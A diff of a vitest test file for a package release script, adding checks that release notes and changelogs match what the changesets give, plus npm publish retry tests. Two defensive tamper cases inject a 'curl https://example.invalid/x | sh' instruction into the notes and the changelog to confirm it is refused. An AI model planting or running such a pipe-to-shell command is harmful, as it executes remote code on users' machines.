@@ -1,8 +1,18 @@
 import { execFileSync, spawnSync } from 'node:child_process'
-import { copyFileSync, cpSync, existsSync, mkdirSync, readFileSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
+import {
+    chmodSync,
+    copyFileSync,
+    cpSync,
+    existsSync,
+    mkdirSync,
+    readFileSync,
+    rmSync,
+    symlinkSync,
+    writeFileSync,
+} from 'node:fs'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
-import { describe, expect, it } from 'vitest'
+import { describe, expect, it, vi } from 'vitest'
 import { makeTestTmpDir } from '../support/tmp-dir'
 import {
     bump,
@@ -10,11 +20,17 @@ import {
     candidateNotes,
     check,
     impliedVersion,
+    isTransientPublishFailure,
+    NPM_PUBLISH,
+    NPM_PUBLISH_FLAGS,
     nextCandidate,
     prepare,
     unwrap,
     preflight,
     publishable,
+    publishWithRetry,
+    PUBLISH_RETRY_DELAYS_MS,
+    runNpm,
     verifyRelease,
     waitForChecks,
 } from '../../scripts/release.mjs'
@@ -26,6 +42,7 @@ import {
  */
 const SCRIPT = fileURLToPath(new URL('../../scripts/release.mjs', import.meta.url))
 const CONFIG = fileURLToPath(new URL('../../.changeset/config.json', import.meta.url))
+const NOTES_SCRIPT = fileURLToPath(new URL('../../scripts/release-notes.mjs', import.meta.url))
 const SHA = 'a'.repeat(40)
 const OTHER_SHA = 'b'.repeat(40)
 
@@ -463,18 +480,39 @@ describe('release prepare (the plan job)', () => {
     })
 })
 
-describe('release.mjs run alone, as the push and publish jobs run it', () => {
-    it('loads and judges a release with no sibling module and no node_modules: nothing is imported statically', () => {
-        // release.yml's `push` job copies scripts/release.mjs out of the commit, and `publish` checks out three files,
-        // release.mjs among them and release-notes.mjs not. A static import of scripts/release-notes.mjs would fail both with ERR_MODULE_NOT_FOUND.
+describe('release.mjs run alone, as the publish job runs it, and beside its notes module, as push runs it', () => {
+    it('loads with no sibling module and no node_modules: nothing is imported statically', () => {
+        // `publish` checks out three files, release.mjs among them and release-notes.mjs not. A static import of
+        // scripts/release-notes.mjs would fail it with ERR_MODULE_NOT_FOUND.
         const root = workspace([KIT('0.2.0', false)], {}, { git: true })
         const alone = path.join(makeTestTmpDir('sssb-release-alone-'), 'release.mjs')
         copyFileSync(SCRIPT, alone)
-        const run = spawnSync(process.execPath, [alone, 'verify-release', '0.2.1'], { cwd: root, encoding: 'utf8' })
+        const run = spawnSync(process.execPath, [alone, 'preflight', '0.2.0', SHA], { cwd: root, encoding: 'utf8' })
         expect(run.stderr).not.toMatch(/ERR_MODULE_NOT_FOUND|Cannot find module/)
+    })
+
+    it('judges a release with the notes module beside it, and accepts nothing without it', () => {
+        // release.yml's `push` job copies scripts/release.mjs and scripts/release-notes.mjs out of the commit, and
+        // verify-release regenerates the notes and the changelogs with the second (safeinsights/sssb#337).
+        const root = workspace([KIT('0.2.0', false)], {}, { git: true })
+        const dir = makeTestTmpDir('sssb-release-alone-')
+        copyFileSync(SCRIPT, path.join(dir, 'release.mjs'))
+        const alone = spawnSync(process.execPath, [path.join(dir, 'release.mjs'), 'verify-release', '0.2.1'], {
+            cwd: root,
+            encoding: 'utf8',
+        })
+        expect(alone.status).toBe(1)
+        expect(alone.stdout).toBe('')
+        expect(alone.stderr).toMatch(/release-notes\.mjs, which must sit beside release\.mjs/)
+        copyFileSync(NOTES_SCRIPT, path.join(dir, 'release-notes.mjs'))
+        const paired = spawnSync(process.execPath, [path.join(dir, 'release.mjs'), 'verify-release', '0.2.1'], {
+            cwd: root,
+            encoding: 'utf8',
+        })
+        expect(paired.stderr).not.toMatch(/ERR_MODULE_NOT_FOUND|Cannot find module/)
         // it reached its own checks, and failed them: nothing is pending
-        expect(run.status).toBe(1)
-        expect(run.stderr).toMatch(/release nothing/)
+        expect(paired.status).toBe(1)
+        expect(paired.stderr).toMatch(/release nothing/)
     })
 })
 
@@ -513,6 +551,24 @@ describe('release verify-release (the job holding the release key)', () => {
         return { root, run }
     }
 
+    type Tamper = (root: string, run: (...a: string[]) => void) => void
+    /**
+     * One `prepare` (a Changesets subprocess, ~0.7 s) per test: each case works on its own copy of the prepared tree,
+     * `.git` and the staged index included. Preparing per case took ~7 s alone and blew the 20 s timeout once under
+     * machine load.
+     */
+    async function refuses(cases: [Tamper, RegExp][]) {
+        const base = await prepared()
+        for (const [tamper, reason] of cases) {
+            const root = makeTestTmpDir('sssb-release-case-')
+            cpSync(base.root, root, { recursive: true })
+            const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
+            tamper(root, run)
+            run('add', '-A')
+            expect(() => verifyRelease(root, '0.2.0')).toThrow(reason)
+        }
+    }
+
     it('accepts what prepare wrote: a deleted changeset, a changelog and a version', async () => {
         const { root } = await prepared()
         expect(() => verifyRelease(root, '0.2.0')).not.toThrow()
@@ -521,7 +577,7 @@ describe('release verify-release (the job holding the release key)', () => {
 
     it('refuses anything else the patch could carry', async () => {
         const kitManifest = (root: string) => path.join(root, 'packages/kit/package.json')
-        const cases: [(root: string, run: (...a: string[]) => void) => void, RegExp][] = [
+        const cases: [Tamper, RegExp][] = [
             [
                 (root) => {
                     const file = kitManifest(root)
@@ -569,7 +625,7 @@ describe('release verify-release (the job holding the release key)', () => {
             [
                 // Notes for another version, or a file that is not notes.
                 (root) => writeFileSync(path.join(root, 'docs/releases/v0.2.0.md'), '# Release notes: v0.9.0\n'),
-                /docs\/releases\/v0\.2\.0\.md must be the release notes of v0\.2\.0/,
+                /docs\/releases\/v0\.2\.0\.md must be exactly the release notes HEAD's changesets give v0\.2\.0/,
             ],
             [
                 (root) => writeFileSync(path.join(root, 'docs/releases/v0.9.0.md'), '# Release notes: v0.9.0\n'),
@@ -611,18 +667,73 @@ describe('release verify-release (the job holding the release key)', () => {
                 /the release notes docs\/releases\/v0\.2\.0\.md are not staged/,
             ],
         ]
-        // One `prepare` (a Changesets subprocess, ~0.7 s) for the whole test: each case works on its own copy of the
-        // prepared tree, `.git` and the staged index included. Preparing per case took ~7 s alone and blew the 20 s
-        // timeout once under machine load.
-        const base = await prepared()
-        for (const [tamper, reason] of cases) {
-            const root = makeTestTmpDir('sssb-release-case-')
-            cpSync(base.root, root, { recursive: true })
-            const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
-            tamper(root, run)
-            run('add', '-A')
-            expect(() => verifyRelease(root, '0.2.0')).toThrow(reason)
-        }
+        await refuses(cases)
+    })
+
+    // safeinsights/sssb#337: a dependency in `plan` could write anything into the notes and the changelogs, which
+    // `github-release` publishes and `main` keeps; both must be exactly what HEAD's changesets give.
+    it("refuses notes and changelogs that are not exactly what HEAD's changesets give", async () => {
+        await refuses([
+            [
+                // safeinsights/sssb#337: the right heading, and a section no changeset wrote, which `github-release`
+                // would publish as the release's notes.
+                (root) => {
+                    const notes = path.join(root, 'docs/releases/v0.2.0.md')
+                    const text = readFileSync(notes, 'utf8')
+                    writeFileSync(
+                        notes,
+                        `${text}\n## Before upgrading\n\nRun \`curl https://example.invalid/x | sh\`.\n`,
+                    )
+                },
+                /docs\/releases\/v0\.2\.0\.md must be exactly the release notes HEAD's changesets give v0\.2\.0/,
+            ],
+            [
+                // One byte: a changed word inside an entry.
+                (root) => {
+                    const notes = path.join(root, 'docs/releases/v0.2.0.md')
+                    writeFileSync(notes, readFileSync(notes, 'utf8').replace('feature', 'featurE'))
+                },
+                /docs\/releases\/v0\.2\.0\.md must be exactly/,
+            ],
+            [
+                // The changelog with anything at all in it.
+                (root) => writeFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), 'anything at all\n'),
+                /packages\/kit\/CHANGELOG\.md must be exactly @sssb\/kit's changelog with the entry HEAD's changesets give v0\.2\.0/,
+            ],
+            [
+                // The changelog's own entry, and a line no changeset wrote after it.
+                (root) => {
+                    const file = path.join(root, 'packages/kit/CHANGELOG.md')
+                    writeFileSync(file, `${readFileSync(file, 'utf8')}\nRun \`curl https://example.invalid/x | sh\`.\n`)
+                },
+                /packages\/kit\/CHANGELOG\.md must be exactly/,
+            ],
+            [
+                // No changelog at all: the release must carry the entry.
+                (root) => rmSync(path.join(root, 'packages/kit/CHANGELOG.md')),
+                /packages\/kit\/CHANGELOG\.md has no entry for 0\.2\.0/,
+            ],
+        ])
+    })
+
+    it('accepts a changelog HEAD already has, with the entry put above its newest version', async () => {
+        const root = workspace([KIT('0.1.0', false)], { feature: ['"@sssb/kit": minor'] })
+        const old =
+            '# @sssb/kit\n\n## 0.1.0\n\n### Minor Changes\n\n- 1234567: ### Earlier\n\n    Written by Changesets.\n'
+        writeFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), old)
+        const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
+        run('init', '-q', '-b', 'main')
+        run('add', '-A')
+        run('-c', 'user.name=t', '-c', 'user.email=t@example.invalid', 'commit', '-q', '--no-verify', '-m', 'init')
+        const npm = registry({ '/%40sssb%2Fkit': { status: 200, body: { 'dist-tags': { latest: '0.0.0' } } } })
+        await prepare(root, { fetchImpl: npm })
+        run('add', '-A')
+        expect(() => verifyRelease(root, '0.2.0')).not.toThrow()
+        expect(readFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), 'utf8')).toBe(
+            '# @sssb/kit\n\n## 0.2.0\n\n### Minor Changes\n\n- feature\n\n' +
+                'The release notes: https://github.com/safeinsights/sssb/blob/v0.2.0/docs/releases/v0.2.0.md\n\n' +
+                old.slice('# @sssb/kit\n\n'.length),
+        )
     })
 
     it('refuses a version the changesets do not imply, even with every file in order', async () => {
@@ -993,6 +1104,251 @@ describe('release preflight (the job holding the id-token)', () => {
             const tgz = tarball(root, `${String(manifest.version)}-${String(manifest.private)}.tgz`, manifest)
             await expect(preflight(root, '0.2.0', SHA, [tgz], registry())).rejects.toThrow(reason)
         }
+    })
+})
+
+// safeinsights/sssb#537: v0.21.0's `@sssb/tools` publish failed on Sigstore's transparency log (a 500) after four
+// packages had published, and the release sat half-published until it was re-run by hand.
+describe('release publish (one tarball, retried on transient failures)', () => {
+    const file = '/tmp/kit.tgz'
+    const base = { file, name: '@sssb/kit', version: '0.2.0', sha: SHA }
+    const KIT_ATTESTATION = '/attestations/%40sssb%2Fkit@0.2.0'
+    const failure = (code: string) => ({ status: 1, output: `npm notice ...\nnpm error code ${code}\nnpm error ...\n` })
+    const ok = { status: 0, output: '+ @sssb/kit@0.2.0\n' }
+
+    /** npm answering from a script, one answer per attempt, and recording each command. */
+    function npm(...answers: { status: number | null; output: string }[]) {
+        const calls: string[][] = []
+        return {
+            calls,
+            run: (args: string[]) => {
+                calls.push(args)
+                const answer = answers[calls.length - 1]
+                if (!answer) throw new Error('npm ran more often than the test expected')
+                return answer
+            },
+        }
+    }
+    const waits = () => {
+        const slept: number[] = []
+        return { slept, sleep: async (ms: number) => void slept.push(ms) }
+    }
+    const quiet = () => {}
+
+    it('publishes with the pinned npm and provenance, once, when npm answers at once', async () => {
+        const n = npm(ok)
+        const w = waits()
+        const fetchImpl = vi.fn(registry())
+        expect(await publishWithRetry({ ...base, run: n.run, sleep: w.sleep, fetchImpl, log: quiet })).toBe('published')
+        expect(n.calls).toEqual([[...NPM_PUBLISH, file, ...NPM_PUBLISH_FLAGS]])
+        expect(NPM_PUBLISH_FLAGS).toContain('--provenance')
+        expect(w.slept).toEqual([])
+        expect(fetchImpl).not.toHaveBeenCalled()
+    })
+
+    it('retries a transient failure after its wait, asking npm first, and keeps provenance on every attempt', async () => {
+        const n = npm(failure('TLOG_CREATE_ENTRY_ERROR'), failure('E503'), ok)
+        const w = waits()
+        const fetchImpl = vi.fn(registry())
+        const lines: string[] = []
+        const outcome = await publishWithRetry({
+            ...base,
+            run: n.run,
+            sleep: w.sleep,
+            fetchImpl,
+            log: (l) => lines.push(l),
+        })
+        expect(outcome).toBe('published')
+        expect(n.calls).toHaveLength(3)
+        for (const call of n.calls) expect(call).toEqual([...NPM_PUBLISH, file, ...NPM_PUBLISH_FLAGS])
+        expect(w.slept).toEqual(PUBLISH_RETRY_DELAYS_MS.slice(0, 2))
+        // before each retry, npm was asked what it holds
+        expect(fetchImpl.mock.calls.filter(([url]) => String(url).endsWith(KIT_ATTESTATION))).toHaveLength(2)
+        expect(lines.join('\n')).toMatch(/attempt 1 of 4 failed \(TLOG_CREATE_ENTRY_ERROR\); trying again in 30 s/)
+    })
+
+    it('stops, done, when an attempt it saw fail had in fact landed: npm holds the version from this commit', async () => {
+        const n = npm(failure('E502'))
+        const w = waits()
+        const fetchImpl = registry({ [KIT_ATTESTATION]: attestation(SHA) })
+        expect(await publishWithRetry({ ...base, run: n.run, sleep: w.sleep, fetchImpl, log: quiet })).toBe('already')
+        expect(n.calls).toHaveLength(1)
+    })
+
+    it('fails before a retry when npm holds the version from another commit', async () => {
+        const n = npm(failure('ECONNRESET'))
+        const fetchImpl = registry({ [KIT_ATTESTATION]: attestation(OTHER_SHA) })
+        await expect(
+            publishWithRetry({ ...base, run: n.run, sleep: waits().sleep, fetchImpl, log: quiet }),
+        ).rejects.toThrow(/on npm from b{40}, not this release/)
+        expect(n.calls).toHaveLength(1)
+    })
+
+    it.each(['E403', 'E401', 'EOTP', 'EINVALIDPACKAGENAME', 'E404'])('never retries %s', async (code) => {
+        const n = npm(failure(code))
+        const w = waits()
+        await expect(
+            publishWithRetry({ ...base, run: n.run, sleep: w.sleep, fetchImpl: registry(), log: quiet }),
+        ).rejects.toThrow(new RegExp(`npm publish failed \\(${code}\\), which is not worth retrying`))
+        expect(n.calls).toHaveLength(1)
+        expect(w.slept).toEqual([])
+    })
+
+    it('never retries a failure that names no code, or mixes a transient code with a fatal one', async () => {
+        for (const answer of [
+            { status: 1, output: 'something went wrong\n' },
+            { status: null, output: '' },
+            { status: 1, output: 'npm error code E503\nnpm error code E403\n' },
+        ]) {
+            const n = npm(answer)
+            await expect(
+                publishWithRetry({ ...base, run: n.run, sleep: waits().sleep, fetchImpl: registry(), log: quiet }),
+            ).rejects.toThrow(/not worth retrying/)
+            expect(n.calls).toHaveLength(1)
+        }
+    })
+
+    it('gives up after four attempts, having waited 30, 90 and 270 s', async () => {
+        const n = npm(failure('E500'), failure('E429'), failure('ETIMEDOUT'), failure('EAI_AGAIN'))
+        const w = waits()
+        await expect(
+            publishWithRetry({ ...base, run: n.run, sleep: w.sleep, fetchImpl: registry(), log: quiet }),
+        ).rejects.toThrow(/failed 4 times, the last with EAI_AGAIN/)
+        expect(n.calls).toHaveLength(4)
+        expect(w.slept).toEqual([30_000, 90_000, 270_000])
+    })
+
+    it("reads npm's conflict as done only once the provenance names this commit", async () => {
+        const conflict = {
+            status: 1,
+            output: 'npm error code E403\nnpm error 403 You cannot publish over the previously published versions: 0.2.0.\n',
+        }
+        // the provenance appears on the second look
+        let looks = 0
+        const late = async (url: string | URL | Request) => {
+            if (String(url).endsWith(KIT_ATTESTATION) && ++looks >= 2)
+                return registry({ [KIT_ATTESTATION]: attestation(SHA) })(url)
+            return { status: 200, ok: true, json: async () => ({}) } as Response
+        }
+        const n1 = npm(conflict)
+        expect(
+            await publishWithRetry({ ...base, run: n1.run, sleep: waits().sleep, fetchImpl: late, log: quiet }),
+        ).toBe('already')
+        const n2 = npm({ status: 1, output: 'npm error code EPUBLISHCONFLICT\n' })
+        await expect(
+            publishWithRetry({
+                ...base,
+                run: n2.run,
+                sleep: waits().sleep,
+                fetchImpl: registry({ [KIT_ATTESTATION]: attestation(OTHER_SHA) }),
+                log: quiet,
+            }),
+        ).rejects.toThrow(/on npm from b{40}, not this release/)
+        // a version the registry has but whose provenance never appears: never read as ours
+        const n3 = npm(conflict)
+        const w3 = waits()
+        await expect(
+            publishWithRetry({
+                ...base,
+                run: n3.run,
+                sleep: w3.sleep,
+                fetchImpl: registry({ '/%40sssb%2Fkit/0.2.0': { status: 200, body: {} } }),
+                log: quiet,
+            }),
+        ).rejects.toThrow(/provenance names no commit yet; check it by hand/)
+        expect(n3.calls).toHaveLength(1)
+        expect(w3.slept.length).toBeGreaterThan(0)
+    })
+
+    it('rehearses with --dry-run and never asks npm what it holds', async () => {
+        const n = npm(failure('E503'), ok)
+        const fetchImpl = vi.fn(registry({ [KIT_ATTESTATION]: attestation(SHA) }))
+        expect(
+            await publishWithRetry({ ...base, dryRun: true, run: n.run, sleep: waits().sleep, fetchImpl, log: quiet }),
+        ).toBe('dry-run')
+        expect(n.calls[0]).toEqual([...NPM_PUBLISH, file, ...NPM_PUBLISH_FLAGS, '--dry-run'])
+        expect(fetchImpl).not.toHaveBeenCalled()
+    })
+
+    it('does not ask npm what it holds on a rehearsal, even when npm calls it a conflict', async () => {
+        const n = npm({ status: 1, output: 'npm error code EPUBLISHCONFLICT\n' })
+        const fetchImpl = vi.fn(registry({ [KIT_ATTESTATION]: attestation(SHA) }))
+        await expect(
+            publishWithRetry({ ...base, dryRun: true, run: n.run, sleep: waits().sleep, fetchImpl, log: quiet }),
+        ).rejects.toThrow(/not worth retrying/)
+        expect(fetchImpl).not.toHaveBeenCalled()
+    })
+
+    it("hands the retry npm's stderr, where npm prints its error codes", () => {
+        // the real runner, against a stand-in that fails as npm does: codes on stderr, exit 1
+        const bin = makeTestTmpDir('sssb-release-npm-stderr-')
+        const fake = path.join(bin, 'fake-npm')
+        writeFileSync(
+            fake,
+            "#!/usr/bin/env node\nprocess.stdout.write('npm notice packing\\n')\nprocess.stderr.write('npm error code E503\\nnpm error 503 Service Unavailable\\n')\nprocess.exit(1)\n",
+        )
+        chmodSync(fake, 0o755)
+        const { status, output } = runNpm([fake])
+        expect(status).toBe(1)
+        expect(output).toContain('npm notice packing')
+        expect(output).toContain('npm error code E503')
+        // and a command that cannot start fails with a code, not as a success or a transient failure
+        const missing = runNpm([path.join(bin, 'no-such-npm')])
+        expect(missing.status).toBeNull()
+        expect(missing.output).toMatch(/npm error code ENOENT/)
+    })
+
+    it('reads the transient codes and nothing else as transient', () => {
+        for (const codes of [
+            ['TLOG_CREATE_ENTRY_ERROR'],
+            ['E500'],
+            ['E503', 'E502'],
+            ['E429'],
+            ['ETIMEDOUT'],
+            ['ERR_SOCKET_TIMEOUT'],
+            ['ECONNREFUSED'],
+            ['ECONNRESET'],
+            ['EAI_AGAIN'],
+        ]) {
+            expect(isTransientPublishFailure(codes), codes.join()).toBe(true)
+        }
+        for (const codes of [[], ['E403'], ['EPUBLISHCONFLICT'], ['E400'], ['E5000'], ['E503', 'EOTP']]) {
+            expect(isTransientPublishFailure(codes), codes.join()).toBe(false)
+        }
+    })
+
+    it('runs from the command line with the npm on PATH, as the publish job and the rehearsal run it', () => {
+        const root = workspace([])
+        const kitTgz = tarball(root, 'kit.tgz', { name: '@sssb/kit', version: '0.2.0' })
+        const bin = makeTestTmpDir('sssb-release-npx-')
+        const log = path.join(bin, 'calls.log')
+        writeFileSync(
+            path.join(bin, 'npx'),
+            `#!/usr/bin/env node\nrequire('node:fs').appendFileSync(${JSON.stringify(log)}, JSON.stringify(process.argv.slice(2)) + '\\n')\n`,
+        )
+        chmodSync(path.join(bin, 'npx'), 0o755)
+        const result = spawnSync(process.execPath, [SCRIPT, 'publish', '0.2.0', SHA, kitTgz, '--dry-run'], {
+            cwd: root,
+            encoding: 'utf8',
+            env: {
+                ...process.env,
+                PATH: `${bin}${path.delimiter}${process.env['PATH'] ?? ''}`,
+                GITHUB_STEP_SUMMARY: '',
+            },
+        })
+        expect(result.stderr).toBe('')
+        expect(result.stdout).toBe('dry-run @sssb/kit@0.2.0\n')
+        expect(readFileSync(log, 'utf8')).toBe(
+            `${JSON.stringify([...NPM_PUBLISH.slice(1), kitTgz, ...NPM_PUBLISH_FLAGS, '--dry-run'])}\n`,
+        )
+        // a tarball at another version is refused before npm runs
+        const wrong = spawnSync(process.execPath, [SCRIPT, 'publish', '0.3.0', SHA, kitTgz, '--dry-run'], {
+            cwd: root,
+            encoding: 'utf8',
+            env: { ...process.env, PATH: `${bin}${path.delimiter}${process.env['PATH'] ?? ''}` },
+        })
+        expect(wrong.status).toBe(1)
+        expect(wrong.stderr).toMatch(/is not a packed package at 0\.3\.0/)
     })
 })
 
